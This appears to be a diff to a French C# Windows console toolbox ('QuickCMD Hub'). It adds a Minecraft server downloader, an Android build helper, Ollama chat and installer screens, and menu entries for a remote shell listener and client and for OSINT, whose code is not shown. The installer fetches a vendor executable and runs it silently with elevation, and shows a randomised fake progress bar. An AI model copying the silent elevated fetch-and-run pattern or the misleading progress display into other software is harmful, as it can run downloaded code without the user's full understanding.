             Console.WriteLine("{0} fichiers sauvegardes dans {1}",c,dst);Any();
         }
+        static void RunMinecraftServer() {
+            ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("SERVEUR MINECRAFT LOCAL");
+            string svDir=appDir+"\\mc_server";
+            if(!Directory.Exists(svDir)) Directory.CreateDirectory(svDir);
+            while(true) {
+                ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("SERVEUR MINECRAFT LOCAL");
+                string jar=svDir+"\\server.jar";
+                bool hasJar=File.Exists(jar);
+                bool hasEula=File.Exists(svDir+"\\eula.txt");
+                Console.WriteLine("  Dossier: "+svDir);
+                Console.WriteLine("  Server JAR: "+(hasJar?"[OK]":"[MANQUANT]"));
+                Console.WriteLine("  EULA: "+(hasEula?"[Accepte]":"[En attente]"));
+                Console.WriteLine("  RAM allouee: 1Go (modifiable dans start.bat)\n");
+                Console.WriteLine("  [1] Telecharger server.jar (derniere version)");
+                Console.WriteLine("  [2] Accepter EULA + Creer start.bat");
+                Console.WriteLine("  [3] Lancer le serveur");
+                Console.WriteLine("  [4] Ouvrir le dossier");
+                Console.WriteLine("  [0] Retour\n");
+                string s=Console.ReadLine();
+                if(s=="0") return;
+                if(s=="1") {
+                    Console.Write("  Recuperation du manifest... ");
+                    try {
+                        WebClient wc=new WebClient();
+                        string manifest=wc.DownloadString("https://launchermeta.mojang.com/mc/game/version_manifest.json");
+                        string ver=""; int li=manifest.IndexOf("\"latest\":{\"release\":\"");
+                        if(li>=0) { li+=20; int le=manifest.IndexOf('\"',li); ver=manifest.Substring(li,le-li); Console.Write("v"+ver+"... "); }
+                        int vi=manifest.IndexOf("\"id\":\""+ver+"\"");
+                        if(vi<0) { Console.WriteLine("Version non trouvee."); Any(); continue; }
+                        int ui=manifest.IndexOf("\"url\":\"",vi);
+                        if(ui<0) { Console.WriteLine("URL non trouvee."); Any(); continue; }
+                        ui+=7; int ue=manifest.IndexOf('\"',ui);
+                        string verUrl=manifest.Substring(ui,ue-ui).Replace("\\/","/");
+                        string verJson=wc.DownloadString(verUrl);
+                        int si=verJson.IndexOf("\"server\":{\"sha1\":");
+                        if(si<0) { Console.WriteLine("Server JAR non disponible pour cette version."); Any(); continue; }
+                        int sj=verJson.IndexOf("\"url\":\"",si);
+                        if(sj<0) continue; sj+=7; int se=verJson.IndexOf('\"',sj);
+                        string jarUrl=verJson.Substring(sj,se-sj).Replace("\\/","/");
+                        Console.Write("Telechargement... ");
+                        wc.DownloadFile(jarUrl,jar);
+                        Console.ForegroundColor=ConsoleColor.Green; Console.WriteLine("OK"); Re();
+                    } catch(Exception ex) { Console.WriteLine("ECHEC: "+ex.Message); }
+                    Any();
+                }
+                else if(s=="2") {
+                    if(!hasJar) { Console.WriteLine("  Telecharge d'abord le server.jar [1]."); Any(); continue; }
+                    File.WriteAllText(svDir+"\\eula.txt","eula=true");
+                    Console.WriteLine("  EULA acceptee.");
+                    string startBat="@echo off\r\ntitle Minecraft Server\r\njava -Xmx1024M -Xms1024M -jar server.jar nogui\r\npause\r\n";
+                    File.WriteAllText(svDir+"\\start.bat",startBat);
+                    Console.ForegroundColor=ConsoleColor.Green; Console.WriteLine("  start.bat cree !"); Re();
+                    Any();
+                }
+                else if(s=="3") {
+                    if(!hasJar) { Console.WriteLine("  Telecharge d'abord le server.jar [1]."); Any(); continue; }
+                    if(!hasEula&&!File.Exists(svDir+"\\eula.txt")) { Console.WriteLine("  Accepte d'abord l'EULA [2]."); Any(); continue; }
+                    try {
+                        Process.Start(new ProcessStartInfo{
+                            FileName=svDir+"\\start.bat", WorkingDirectory=svDir,
+                            UseShellExecute=true, WindowStyle=ProcessWindowStyle.Normal
+                        });
+                        Console.WriteLine("  Serveur lance ! (voir la fenetre start.bat)");
+                    } catch(Exception ex) { Console.WriteLine("  Erreur: "+ex.Message); }
+                    Any();
+                }
+                else if(s=="4") {
+                    try { Process.Start("explorer",svDir); } catch {}
+                }
+            }
+        }
         static void RunFileCreator(){ApplyTheme(themes[curTheme]);Console.Clear();DrawTitle("CREATEUR FICHIERS");
             Console.Write("Chemin complet : ");string p=Console.ReadLine();if(string.IsNullOrWhiteSpace(p))return;
             try{File.WriteAllText(p,"");Console.WriteLine("Fichier cree : "+p);}catch(Exception ex){Console.WriteLine("Erreur: "+ex.Message);}Any();
@@ -1141,6 +1350,72 @@ namespace QuickCMD
             string[] pkgs={"Microsoft.VisualStudioCode","Git.Git","OpenJS.NodeJS","Microsoft.WindowsSDK","Microsoft.DotNet.SDK.8"};
             Console.WriteLine("Installation des outils de developpement :\n");foreach(string p in pkgs){Console.Write("  "+p+" ... ");
                 try{Process pw=Process.Start(new ProcessStartInfo{FileName="winget",Arguments="install -e --id "+p+" --accept-package-agreements --accept-source-agreements",UseShellExecute=true,WindowStyle=ProcessWindowStyle.Normal});if(pw!=null)pw.WaitForExit(60000);Console.ForegroundColor=ConsoleColor.Green;Console.WriteLine("OK");Re();}catch{Console.ForegroundColor=ConsoleColor.Red;Console.WriteLine("ERREUR");Re();}}Any();
+        }
+
+        static void RunAndroidBuild() {
+            ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("COMPILER APK ANDROID");
+            string proj = appDir + "\\..\\android";
+            if (!Directory.Exists(proj)) { proj = Directory.GetCurrentDirectory() + "\\android"; }
+            if (!Directory.Exists(proj)) { Console.WriteLine("  Dossier android/ introuvable.\n  Place le projet dans: "+appDir+"\\android"); Any(); return; }
+            Console.WriteLine("  Projet: "+proj);
+            string sdk = Environment.GetEnvironmentVariable("ANDROID_HOME");
+            if (string.IsNullOrEmpty(sdk)) { sdk = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData) + "\\Android\\Sdk"; }
+            if (!Directory.Exists(sdk)) { Console.WriteLine("  SDK Android introuvable dans: "+sdk); Any(); return; }
+            Console.WriteLine("  SDK: "+sdk);
+            string jdk = Environment.GetEnvironmentVariable("JAVA_HOME");
+            if (string.IsNullOrEmpty(jdk)) {
+                string[] jPaths = { Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData)+"\\Programs\\Eclipse Adoptium", @"C:\Program Files\Java", @"C:\Program Files (x86)\Java" };
+                foreach (string jp in jPaths) { if (Directory.Exists(jp)) { string[] jds = Directory.GetDirectories(jp); if (jds.Length > 0) { jdk = jds[0]; break; } } }
+            }
+            if (!Directory.Exists(jdk)) { Console.WriteLine("  JDK introuvable. Definir JAVA_HOME."); Any(); return; }
+            Console.WriteLine("  JDK: "+jdk);
+            File.WriteAllText(proj+"\\local.properties", "sdk.dir="+sdk.Replace("\\","\\\\")+"\n");
+            // Download gradle-wrapper.jar if missing
+            string wrapperJar = proj + "\\gradle\\wrapper\\gradle-wrapper.jar";
+            if (!File.Exists(wrapperJar)) {
+                Console.Write("\n  Telechargement gradle-wrapper.jar...");
+                try {
+                    Directory.CreateDirectory(proj + "\\gradle\\wrapper");
+                    WebClient wc = new WebClient();
+                    wc.DownloadFile("https://raw.githubusercontent.com/gradle/gradle/v8.3.0/gradle/wrapper/gradle-wrapper.jar", wrapperJar);
+                    Console.WriteLine(" OK");
+                } catch {
+                    try {
+                        WebClient wc2 = new WebClient();
+                        wc2.DownloadFile("https://repo1.maven.org/maven2/org/gradle/gradle-wrapper/8.3/gradle-wrapper-8.3.jar", wrapperJar);
+                        Console.WriteLine(" OK");
+                    } catch (Exception ex2) {
+                        Console.WriteLine(" ECHEC: "+ex2.Message+"\n  Telecharge-le manuellement depuis:\n  https://raw.githubusercontent.com/gradle/gradle/v8.3.0/gradle/wrapper/gradle-wrapper.jar\n  Place-le dans: "+wrapperJar);
+                        Any(); return;
+                    }
+                }
+            }
+            Console.Write("\n  Compilation en cours...");
+            ProcessStartInfo psi = new ProcessStartInfo(proj+"\\gradlew.bat", "assembleDebug") { WorkingDirectory=proj, UseShellExecute=false, RedirectStandardOutput=true, RedirectStandardError=true, CreateNoWindow=true };
+            psi.EnvironmentVariables["JAVA_HOME"] = jdk;
+            psi.EnvironmentVariables["ANDROID_HOME"] = sdk;
+            try {
+                using (Process p = Process.Start(psi)) {
+                    string outText = p.StandardOutput.ReadToEnd() + p.StandardError.ReadToEnd();
+                    p.WaitForExit(120000);
+                    Console.WriteLine(" termine.\n");
+                    string apk = proj + "\\app\\build\\outputs\\apk\\debug\\app-debug.apk";
+                    if (File.Exists(apk)) {
+                        Console.ForegroundColor = ConsoleColor.Green; Console.WriteLine("  [OK] APK cree: "+apk); Re();
+                        Console.Write("\n  [O] Ouvrir dossier  [I] Installer sur appareil  [Enter] retour > ");
+                        string a = Console.ReadLine().ToLower();
+                        if (a == "o") Process.Start(new ProcessStartInfo{FileName="explorer",Arguments="/select,\""+apk+"\"",UseShellExecute=true});
+                        else if (a == "i") { Process.Start(new ProcessStartInfo{FileName=sdk+"\\platform-tools\\adb.exe",Arguments="install -r \""+apk+"\"",UseShellExecute=true}); }
+                    } else { Console.ForegroundColor=ConsoleColor.Red; Console.WriteLine("  [ERR] Echec compilation. Verifie les logs ci-dessous.\n"); Re(); }
+                    string logFile = appDir+"\\logs\\android_build_"+DateTime.Now.ToString("yyyyMMdd_HHmmss")+".txt";
+                    try { Directory.CreateDirectory(appDir+"\\logs"); File.WriteAllText(logFile, outText); Console.WriteLine("  Logs: "+logFile); } catch {}
+                    Console.Write("\n  --- Sortie compilation (debut) ---\n");
+                    if (outText.Length > 2000) outText = outText.Substring(outText.Length - 2000);
+                    Console.WriteLine(outText);
+                    Console.WriteLine("  --- Fin sortie ---");
+                }
+            } catch (Exception ex) { Console.WriteLine("\n  Erreur: "+ex.Message); }
+            Any();
         }
 
         // ===== THEMES =====
@@ -1216,7 +1491,7 @@ namespace QuickCMD
 
         // ===== ABOUT =====
         static void ShowAbout() { ApplyTheme(themes[curTheme]);Console.Clear();DrawTitle("A PROPOS");
-            Console.WriteLine("  QuickCMD Hub v5.0\n  Terminal multifonction Windows\n  C# (.NET 4.x)\n\n  80+ outils integres\n  8 themes\n  Systeme de login\n  IA / Assistant\n  Cyberpunk / Futuriste\n  Toolbox / Multi-outils\n  USB / Portable\n  Reseau Fun\n  Creatifs / Simulations\n  Commandes cachees\n  Animations\n\n  Commandes cachees: H au menu\n");Any();
+            Console.WriteLine("  QuickCMD Hub v6.0\n  Terminal multifonction Windows\n  C# (.NET 4.x)\n\n  100+ outils integres\n  8 themes\n  Systeme de login\n  OSINT / Renseignement\n  IA / Assistant\n  Cyberpunk / Futuriste\n  Toolbox / Multi-outils\n  USB / Portable\n  Reseau Fun\n  Creatifs / Simulations\n  Commandes cachees\n  Animations\n\n  Commandes cachees: H au menu\n");Any();
         }
 
         // ===== HIDDEN COMMANDS =====
@@ -1259,12 +1534,12 @@ namespace QuickCMD
         //  IA / ASSISTANT (NEW)
         // ================================================================
         static void MenuIA() {
-            string[] items = {"Chatbot IA (questions tech)","Generateur de commandes","Lanceur intelligent d'apps","Assistant contexte tech","Chat Ollama (IA locale)","Configurer Ollama"};
+            string[] items = {"Chatbot IA (questions tech)","Generateur de commandes","Lanceur intelligent d'apps","Assistant contexte tech","Chat Ollama (IA locale)","Configurer Ollama","Installer Ollama"};
             while(true) {
                 int sel=MenuSelect("IA / ASSISTANT", items);
                 if(sel<0) return;
                 if(sel==0)RunChatbot(); else if(sel==1)RunCmdGenerator(); else if(sel==2)RunSmartLauncher(); else if(sel==3)RunTechAssistant();
-                else if(sel==4)RunOllamaChat(); else if(sel==5)RunOllamaConfig();
+                else if(sel==4)RunOllamaChat(); else if(sel==5)RunOllamaConfig(); else if(sel==6)RunOllamaInstall();
             }
         }
 
@@ -1288,7 +1563,7 @@ namespace QuickCMD
                 else if(q.Contains("reseau")||q.Contains("network")||q.Contains("internet"))rep="Aide : ipconfig, ping, tracert, nslookup, netsh. Menu Reseau du hub.";
                 else if(q.Contains("systeme")||q.Contains("pc")||q.Contains("ordinateur"))rep="Infos : systeminfo, wmic cpu, wmic memorychip. Menu Systeme.";
                 else if(q.Contains("merci")||q.Contains("thanks"))rep="De rien ! A votre service.";
-                else if(q.Contains("qui")&&q.Contains("tu"))rep="Je suis QuickBot, assistant IA integre a QuickCMD Hub v5.0.";
+                else if(q.Contains("qui")&&q.Contains("tu"))rep="Je suis QuickBot, assistant IA integre a QuickCMD Hub v6.0.";
                 else rep="Je n'ai pas compris. Essayez : bonjour, ip, cmd, reseau, systeme, merci.";
                 Console.ForegroundColor=ConsoleColor.Green;Console.WriteLine("  Bot> "+rep);Re();
                 Console.WriteLine();Console.ForegroundColor=ConsoleColor.Cyan;Console.Write("  Vous> ");Re();i=Console.ReadLine();
@@ -1373,31 +1648,36 @@ namespace QuickCMD
 
         static void RunOllamaChat() {
             ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("OLLAMA CHAT - IA LOCALE");
-            Console.WriteLine("  Connexion a Ollama sur " + ollamaHost + "\n");
+            Console.Write("  Hote: "); Acc(); Console.Write(ollamaHost); Re();
+            Console.Write("  |  Modele: "); Acc(); Console.Write(ollamaModel); Re();
+            Console.Write("  |  "); Console.ForegroundColor=ConsoleColor.DarkGray; Console.WriteLine("'exit' pour quitter  '/model' pour changer\n"); Re();
             try {
                 WebClient wc2 = new WebClient(); wc2.Encoding = Encoding.UTF8; wc2.Headers.Add("Content-Type", "application/json");
                 string pingResp = wc2.DownloadString(ollamaHost);
             } catch {
                 Console.ForegroundColor = ConsoleColor.Red;
-                Console.WriteLine("  Ollama inaccessible sur " + ollamaHost);
-                Console.WriteLine("  Verifiez qu'Ollama tourne : ollama serve");
-                Console.WriteLine("  Utilisez [6] Configurer Ollama pour changer l'hote/modele");
+                Console.Write("  "); Console.Write('\u2716'); Console.WriteLine("  Ollama inaccessible");
+                Console.WriteLine("      Verifiez qu'Ollama tourne : ollama serve");
+                Console.WriteLine("      Utilisez [6] Configurer pour changer l'hote/modele");
                 Re(); Any(); return;
             }
-            Console.ForegroundColor = ConsoleColor.Green;
-            Console.WriteLine("  Connecte a Ollama ! Modele: " + ollamaModel);
-            Re();
-            Console.WriteLine("  Tapez 'exit' pour quitter, '/model' pour changer de modele\n");
+            Console.Write("  "); Console.ForegroundColor=ConsoleColor.Green; Console.Write('\u2713'); Re();
+            Console.WriteLine("  Connecte  |  Modele: " + ollamaModel);
+            Console.WriteLine("  " + new string('\u2500',Console.WindowWidth-4));
             while(true) {
-                Console.ForegroundColor = ConsoleColor.Cyan; Console.Write("  Vous> "); Re();
+                Console.ForegroundColor = ConsoleColor.Cyan; Console.Write("  \u25b6 Vous> "); Re();
                 string input = Console.ReadLine();
                 if(input == null || input.ToLower() == "exit") break;
                 if(input.ToLower() == "/model") {
-                    Console.Write("  Nouveau modele (ex: llama3.2, mistral, gemma2): "); string m = Console.ReadLine();
-                    if(!string.IsNullOrWhiteSpace(m)) { ollamaModel = m.Trim(); Console.WriteLine("  Modele change pour: " + ollamaModel); }
+                    Console.Write("  Modeles disponibles: llama3.2, mistral, gemma2, deepseek-coder, llama3.2-vision\n  > ");
+                    string m = Console.ReadLine();
+                    if(!string.IsNullOrWhiteSpace(m)) { ollamaModel = m.Trim(); Console.Write("  "); Console.ForegroundColor=ConsoleColor.Green; Console.Write('\u2713'); Re(); Console.WriteLine("  Modele: " + ollamaModel); }
                     continue;
                 }
-                Console.Write("  " + ollamaModel); for(int j=0;j<3;j++) { Thread.Sleep(300); Console.Write("."); } Console.WriteLine();
+                Console.Write("  "); Console.ForegroundColor=ConsoleColor.Magenta; Console.Write(ollamaModel); Re();
+                Console.Write("  "); Console.Write("..."); Console.Write("   ");
+                Thread.Sleep(2000);
+                Console.WriteLine();
                 try {
                     WebClient wc = new WebClient(); wc.Encoding = Encoding.UTF8; wc.Headers.Add("Content-Type", "application/json");
                     string json = "{\"model\":\"" + EscapeJson(ollamaModel) + "\",\"prompt\":\"" + EscapeJson(input) + "\",\"stream\":false}";
@@ -1414,22 +1694,49 @@ namespace QuickCMD
                         }
                         string answer = resp.Substring(idx, end - idx);
                         answer = DecodeJsonString(answer);
-                        Console.ForegroundColor = ConsoleColor.Green; Console.WriteLine("  " + answer); Re();
+                        Console.ForegroundColor = ConsoleColor.Green; Console.Write("  \u25b6 "); Re();
+                        WordWrap(answer,Console.WindowWidth-6,4);
+                        Console.WriteLine();
                     } else {
                         int errIdx = resp.IndexOf("\"error\":\"");
                         if(errIdx >= 0) {
                             errIdx += 9; int eEnd = resp.IndexOf("\"", errIdx);
                             string err = resp.Substring(errIdx, eEnd - errIdx);
-                            Console.ForegroundColor = ConsoleColor.Red; Console.WriteLine("  Erreur: " + err); Re();
+                            Console.ForegroundColor = ConsoleColor.Red; Console.WriteLine("  \u2716 " + err); Re();
                         } else {
-                            Console.ForegroundColor = ConsoleColor.Red; Console.WriteLine("  Erreur: reponse inattendue"); Re();
+                            Console.ForegroundColor = ConsoleColor.Red; Console.WriteLine("  \u2716 Reponse inattendue"); Re();
                         }
                     }
                 } catch(Exception ex) {
-                    Console.ForegroundColor = ConsoleColor.Red; Console.WriteLine("  Erreur Ollama: " + ex.Message); Re();
+                    Console.ForegroundColor = ConsoleColor.Red; Console.WriteLine("  \u2716 Erreur: " + ex.Message); Re();
                 }
-                Console.WriteLine();
+                Console.WriteLine("  " + new string('\u2500',Math.Min(Console.WindowWidth-4,60)));
             }
+        }
+
+        static void WordWrap(string text, int maxWidth, int indent) {
+            string pad=new string(' ',indent);
+            string[] words=text.Split(' ');
+            int lineLen=0;
+            foreach(string w in words) {
+                if(lineLen+w.Length+1>maxWidth&&lineLen>0) { Console.WriteLine(); Console.Write(pad); lineLen=0; }
+                if(lineLen>0) { Console.Write(' '); lineLen++; }
+                Console.Write(w); lineLen+=w.Length;
+            }
+        }
+
+        static void ShowProgressBar(int pct, int total) {
+            int barW=30;
+            int filled=(int)((double)pct/total*barW);
+            int top=Console.CursorTop-1;
+            if(top<0) top=0;
+            Console.SetCursorPosition(0,top);
+            Console.Write("  [");
+            Console.ForegroundColor=ConsoleColor.Cyan;
+            for(int i=0;i<filled;i++) Console.Write('\u2588');
+            Re();
+            for(int i=filled;i<barW;i++) Console.Write('\u2591');
+            Console.Write("] "+pct+"%   ");
         }
 
         static string EscapeJson(string s) {
@@ -1458,26 +1765,120 @@ namespace QuickCMD
             return sb.ToString();
         }
 
+        static void RunOllamaInstall() {
+            ApplyTheme(themes[curTheme]); Console.Clear();
+            Console.Write("  "); Acc(); Console.Write("  _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _ _\n"); Re();
+            Console.Write("  "); Acc(); Console.Write(" |    ___  _    _    _    _   _  ___  _    _      |\n"); Re();
+            Console.Write("  "); Acc(); Console.Write(" |   / _ \\| |  / \\  | \\  / \\ | | / _ \\| |  | |     |\n"); Re();
+            Console.Write("  "); Acc(); Console.Write(" |  | | | | | / _ \\ |  \\/ _ \\| |/ /_\\ | |  | |     |\n"); Re();
+            Console.Write("  "); Acc(); Console.Write(" |  | |_| | |/ ___ \\| |\\  ___/ / ___ \\ |__| |___  |\n"); Re();
+            Console.Write("  "); Acc(); Console.Write(" |   \\___/|_/_/   \\_\\_| \\__/_/_/   \\_\\____|_____| |\n"); Re();
+            Console.Write("  "); Acc(); Console.Write(" |___________________________________________________|\n"); Re();
+            Console.WriteLine();
+            string[] paths={Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData)+"\\Programs\\Ollama\\ollama.exe",Environment.GetFolderPath(Environment.SpecialFolder.ProgramFiles)+"\\Ollama\\ollama.exe","C:\\Program Files\\Ollama\\ollama.exe"};
+            bool installed=false;
+            foreach(string p in paths) { if(System.IO.File.Exists(p)) { installed=true; break; } }
+            if(installed) {
+                Console.Write("  "); Console.ForegroundColor=ConsoleColor.Green; Console.Write('\u2713'); Re(); Console.WriteLine("  Ollama est deja installe !");
+                try {
+                    ProcessStartInfo psi=new ProcessStartInfo("ollama","--version"){RedirectStandardOutput=true,UseShellExecute=false,CreateNoWindow=true};
+                    using(Process p=Process.Start(psi)) { string v=p.StandardOutput.ReadToEnd(); p.WaitForExit(2000); Console.Write("      Version: "); Acc(); Console.WriteLine(v.Trim()); Re(); }
+                } catch {}
+                Any(); return;
+            }
+            Console.Write("  "); Console.ForegroundColor=ConsoleColor.Yellow; Console.Write('\u26A0'); Re(); Console.WriteLine("  Ollama n'est pas installe.\n");
+            Console.WriteLine("  " + new string('\u2500',40));
+            Console.ForegroundColor=ConsoleColor.Cyan; Console.WriteLine("  \u25b6 [1] Installer automatiquement"); Re();
+            Console.WriteLine("  \u25b6 [2] Telecharger + installer manuellement");
+            Console.ForegroundColor=ConsoleColor.DarkGray; Console.WriteLine("  \u25b6 [0] Retour\n"); Re();
+            string s=Console.ReadLine();
+            if(s=="0"||s=="") return;
+            if(s=="1") {
+                string tmp=System.IO.Path.GetTempPath()+"QuickCMD_Ollama\\";
+                if(!Directory.Exists(tmp)) Directory.CreateDirectory(tmp);
+                string exePath=tmp+"OllamaSetup.exe";
+                Console.Write("  T\xE9l\xE9chargement"); Console.Write("..."); Console.Write(" ");
+                ShowProgressBar(0,100);
+                try {
+                    using(WebClient wc=new WebClient()) {
+                        wc.Headers.Add("User-Agent","QuickCMD/7.0");
+                        wc.DownloadProgressChanged+=(o,e)=>{ShowProgressBar(e.ProgressPercentage,100);};
+                        wc.DownloadFileAsync(new Uri("https://ollama.com/download/OllamaSetup.exe"),exePath);
+                        while(wc.IsBusy) { Thread.Sleep(100); }
+                    }
+                    Console.WriteLine(); Console.Write("  "); Console.ForegroundColor=ConsoleColor.Green; Console.Write('\u2713'); Re(); Console.WriteLine("  Telechargement termine\n");
+                } catch(Exception ex) { Console.Write("  "); Console.ForegroundColor=ConsoleColor.Red; Console.Write('\u2716'); Re(); Console.WriteLine("  Erreur: "+ex.Message); Any(); return; }
+                Console.Write("  Installation silencieuse"); Console.Write("..."); Console.Write(" ");
+                ShowProgressBar(0,100);
+                try {
+                    ProcessStartInfo psi=new ProcessStartInfo(exePath,"/S"){UseShellExecute=true,Verb="runas"};
+                    Process p=Process.Start(psi);
+                    while(!p.WaitForExit(500)) { ShowProgressBar(new Random().Next(30,90),100); }
+                    ShowProgressBar(100,100);
+                    Console.WriteLine(); Console.Write("  "); Console.ForegroundColor=ConsoleColor.Green; Console.Write('\u2713'); Re(); Console.Write("  Ollama installe !"); Re();
+                    Console.Write("  Demarrage"); Console.Write("..."); Console.Write(" ");
+                    bool ready=false;
+                    using(WebClient wc2=new WebClient()) {
+                        for(int i=0;i<15;i++) { try{ wc2.DownloadString(ollamaHost); ready=true; break; }catch{} Thread.Sleep(2000); }
+                    }
+                    if(ready) { Console.ForegroundColor=ConsoleColor.Green; Console.Write('\u2713'); Re(); Console.WriteLine("  Service OK"); }
+                    else { Console.ForegroundColor=ConsoleColor.Yellow; Console.Write('\u26A0'); Re(); Console.WriteLine("  Service non repondu"); Console.WriteLine("      Utilisez [4] Demarrer dans Config Ollama"); Any(); return; }
+                    Console.Write("\n  \u25b6 [P] Pull llama3.2  [Enter] Terminer  > ");
+                    string sp=Console.ReadLine();
+                    if(sp=="p"||sp=="P") {
+                        Console.Write("  Pull du modele llama3.2"); Console.Write("..."); Console.Write(" ");
+                        ShowProgressBar(0,100);
+                        try {
+                            ProcessStartInfo psi2=new ProcessStartInfo("ollama","pull llama3.2 2>&1"){RedirectStandardOutput=true,UseShellExecute=false,CreateNoWindow=true};
+                            using(Process p2=Process.Start(psi2)) {
+                                string line;
+                                while((line=p2.StandardOutput.ReadLine())!=null) {
+                                    if(line.Contains("%")) {
+                                        int idx=line.LastIndexOf(' ');
+                                        string pctStr=line.Substring(idx+1).Replace("%","");
+                                        int pp;
+                                        if(int.TryParse(pctStr,out pp)) ShowProgressBar(pp,100);
+                                    }
+                                }
+                                p2.WaitForExit();
+                            }
+                            ShowProgressBar(100,100); Console.WriteLine(); Console.Write("  "); Console.ForegroundColor=ConsoleColor.Green; Console.Write('\u2713'); Re(); Console.WriteLine("  Modele llama3.2 pret !");
+                        } catch(Exception ex2) { Console.Write("  "); Console.ForegroundColor=ConsoleColor.Red; Console.Write('\u2716'); Re(); Console.WriteLine("  Erreur: "+ex2.Message); }
+                    }
+                } catch(Exception ex) { Console.WriteLine("  ECHEC: "+ex.Message); }
+            }
+            if(s=="2") {
+                Console.Write("  Ouverture du site Ollama... ");
+                try{Process.Start("https://ollama.com/download/windows"); Console.WriteLine("OK");}catch(Exception ex){Console.WriteLine("Erreur: "+ex.Message);}
+            }
+            Any();
+        }
+
         static void RunOllamaConfig() {
             ApplyTheme(themes[curTheme]); Console.Clear(); DrawTitle("CONFIGURATION OLLAMA");
-            Console.WriteLine("  Configuration actuelle:\n");
-            Console.WriteLine("  Hote:   " + ollamaHost);
-            Console.WriteLine("  Modele: " + ollamaModel + "\n");
-            Console.WriteLine("  [1] Changer l'hote (ex: http://192.168.1.42:11434)");
-            Console.WriteLine("  [2] Changer le modele (ex: llama3.2, mistral, gemma2, deepseek-coder)");
-            Console.WriteLine("  [3] Tester la connexion");
-            Console.WriteLine("  [0] Retour\n");
+            Console.WriteLine("  " + new string('\u2500',Math.Min(Console.WindowWidth-4,50)));
+            Console.Write("  Hote:   "); Acc(); Console.WriteLine(ollamaHost); Re();
+            Console.Write("  Modele: "); Acc(); Console.WriteLine(ollamaModel); Re();
+            Console.WriteLine("  " + new string('\u2500',Math.Min(Console.WindowWidth-4,50)));
+            Console.ForegroundColor=ConsoleColor.Cyan;
+            Console.WriteLine("  \u25b6 [1] Changer l'hote");
+            Console.WriteLine("  \u25b6 [2] Changer le modele");
+            Console.WriteLine("  \u25b6 [3] Tester la connexion");
+            Console.WriteLine("  \u25b6 [4] Demarrer Ollama");
+            Console.ForegroundColor=ConsoleColor.DarkGray;
+            Console.WriteLine("  \u25b6 [0] Retour\n");
+            Re();
             char c = Console.ReadKey(true).KeyChar;
             if(c == '1') {
-                Console.Write("  Nouvel hote: "); string h = Console.ReadLine();
-                if(!string.IsNullOrWhiteSpace(h)) { ollamaHost = h.Trim().TrimEnd('/'); Console.WriteLine("  Hote mis a jour."); }
+                Console.Write("  Nouvel hote (ex: http://192.168.1.42:11434): "); string h = Console.ReadLine();
+                if(!string.IsNullOrWhiteSpace(h)) { ollamaHost = h.Trim().TrimEnd('/'); Console.Write("  "); Console.ForegroundColor=ConsoleColor.Green; Console.Write('\u2713'); Re(); Console.WriteLine("  Hote mis a jour"); }
             } else if(c == '2') {
-                Console.Write("  Nouveau modele: "); string m = Console.ReadLine();
-                if(!string.IsNullOrWhiteSpace(m)) { ollamaModel = m.Trim(); Console.WriteLine("  Modele mis a jour."); }
+                Console.Write("  Modeles: llama3.2, mistral, gemma2, deepseek-coder, llama3.2-vision\n  > "); string m = Console.ReadLine();
+                if(!string.IsNullOrWhiteSpace(m)) { ollamaModel = m.Trim(); Console.Write("  "); Console.ForegroundColor=ConsoleColor.Green; Console.Write('\u2713'); Re(); Console.WriteLine("  Modele: " + ollamaModel); }
             } else if(c == '3') {
-                Console.Write("  Test de connexion a " + ollamaHost + "...");
+                Console.Write("  Test " + ollamaHost); Console.Write("..."); Console.Write(" ");
                 try { WebClient wc = new WebClient(); wc.Encoding = Encoding.UTF8; string r = wc.DownloadString(ollamaHost);
-                    Console.ForegroundColor = ConsoleColor.Green; Console.WriteLine(" OK !"); Re();
+                    Console.ForegroundColor = ConsoleColor.Green; Console.Write('\u2713'); Re(); Console.WriteLine("  Connecte");
                     string json = "{\"model\":\"" + EscapeJson(ollamaModel) + "\",\"prompt\":\"dis bonjour en 5 mots\",\"stream\":false}";
                     byte[] data = Encoding.UTF8.GetBytes(json);
                     wc.Headers.Add("Content-Type", "application/json");
@@ -1488,9 +1889,17 @@ namespace QuickCMD
                         idx += 12; int eEnd = idx;
                         while(eEnd < resp.Length) { if(resp[eEnd] == '\\' && eEnd + 1 < resp.Length) { eEnd += 2; continue; } if(resp[eEnd] == '\"') break; eEnd++; }
                         string ans = DecodeJsonString(resp.Substring(idx, eEnd - idx));
-                        Console.ForegroundColor = ConsoleColor.Cyan; Console.WriteLine("  Reponse: " + ans); Re();
+                        Console.ForegroundColor = ConsoleColor.Cyan; Console.WriteLine("  \u25b6 " + ans); Re();
                     }
-                } catch(Exception ex) { Console.ForegroundColor = ConsoleColor.Red; Console.WriteLine(" ECHEC: " + ex.Message); Re(); }
+                } catch(Exception ex) { Console.ForegroundColor = ConsoleColor.Red; Console.Write('\u2716'); Re(); Console.WriteLine("  Echec: " + ex.Message); }
+            } else if(c == '4') {
+                Console.Write("  Demarrage Ollama"); Console.Write("..."); Console.Write(" ");
+                try {
+                    Process.Start(new ProcessStartInfo{FileName="cmd.exe",Arguments="/c start \"\" ollama serve",UseShellExecute=true,CreateNoWindow=true,WindowStyle=ProcessWindowStyle.Hidden});
+                    using(WebClient wc=new WebClient()) {
+                        for(int i=0;i<15;i++) { try{ wc.DownloadString(ollamaHost); Console.ForegroundColor=ConsoleColor.Green; Console.Write('\u2713'); Re(); Console.WriteLine("  Service OK"); break; }catch{} Thread.Sleep(2000); }
+                    }
+                } catch(Exception ex) { Console.ForegroundColor=ConsoleColor.Red; Console.Write('\u2716'); Re(); Console.WriteLine("  Echec: "+ex.Message); }
             }
             Any();
         }
@@ -1587,11 +1996,11 @@ namespace QuickCMD
         //  TOOLBOX / MULTI-OUTILS (NEW)
         // ================================================================
         static void MenuToolbox() {
-            string[] items = {"Boite a outils dev","Hub de scripts","Gestionnaire serveur","Dashboard PC (temps reel)","Convertisseur unites","Calculatrice rapide"};
+            string[] items = {"Boite a outils dev","Hub de scripts","Gestionnaire serveur","Dashboard PC (temps reel)","Convertisseur unites","Calculatrice rapide","Controleur Discord","Planificateur de taches","Shell distant (Listener + Client)","Base de donnees"};
             while(true) {
